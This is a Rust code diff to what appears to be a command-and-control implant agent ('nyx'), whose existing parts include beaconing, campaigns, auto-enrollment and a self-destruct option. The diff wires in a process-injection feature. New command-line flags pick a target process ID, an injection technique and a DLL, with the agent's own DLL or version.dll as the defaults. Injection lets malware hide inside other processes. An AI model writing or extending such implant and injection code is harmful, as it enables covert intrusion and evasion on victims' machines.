@@ -19,6 +19,7 @@ use tokio_tungstenite::tungstenite::Message;
 pub mod beacon;
 pub mod dns_client;
 pub mod download;
+pub mod inject;
 mod input_linux;
 pub mod logging;
 pub mod machine;
@@ -48,7 +49,7 @@ pub struct AgentArgs {
     key: std::path::PathBuf,
     #[arg(long, default_value = "default")]
     campaign: String,
-    #[arg(long)]
+    #[arg(long, env = "NYX_SERVER")]
     server: Option<String>,
     #[arg(long, env = "NYX_TOKEN")]
     token: Option<String>,
@@ -56,7 +57,7 @@ pub struct AgentArgs {
     id: Option<String>,
     #[arg(long, value_delimiter = ',')]
     tags: Vec<String>,
-    #[arg(long, default_value = "")]
+    #[arg(long, default_value = "", env = "NYX_TRANSPORT")]
     transport: String,
     #[arg(long)]
     dns_server: Option<String>,
@@ -78,6 +79,14 @@ pub struct AgentArgs {
     auto_enroll: bool,
     #[arg(long)]
     debug: bool,
+    #[arg(long)]
+    inject_pid: Option<u32>,
+    #[arg(long, default_value = "classic")]
+    inject_technique: String,
+    #[arg(long)]
+    inject_dll: Option<String>,
+    #[arg(long)]
+    inject_self_pid: Option<u32>,
 }
 
 pub(crate) enum Event {
@@ -1143,6 +1152,41 @@ fn pinned_server_key(args: &AgentArgs) -> Result<[u8; nyx_noise::KEY_LEN], Strin
 
 pub async fn run(args: AgentArgs) {
     crate::logging::init(args.debug || std::env::var("NYX_DEBUG").ok().as_deref() == Some("1"));
+    if let Some(pid) = args.inject_self_pid {
+        let dll = args.inject_dll.clone().unwrap_or_else(|| {
+            std::env::current_exe()
+                .ok()
+                .and_then(|path| path.parent().map(|dir| dir.join("nyx_agent_dll.dll")))
+                .map(|path| path.display().to_string())
+                .unwrap_or_else(|| "nyx_agent_dll.dll".to_string())
+        });
+        match crate::inject::run(pid, "self", &dll) {
+            Ok(message) => {
+                println!("{message}");
+                std::process::exit(0);
+            }
+            Err(error) => {
+                eprintln!("inject-self: {error}");
+                std::process::exit(1);
+            }
+        }
+    }
+    if let Some(pid) = args.inject_pid {
+        let dll = args
+            .inject_dll
+            .clone()
+            .unwrap_or_else(|| "C:\\Windows\\System32\\version.dll".to_string());
+        match crate::inject::run(pid, &args.inject_technique, &dll) {
+            Ok(message) => {
+                println!("{message}");
+                std::process::exit(0);
+            }
+            Err(error) => {
+                eprintln!("inject: {error}");
+                std::process::exit(1);
+            }
+        }
+    }
     if args.self_delete {
         selfdestruct::arm();
     }
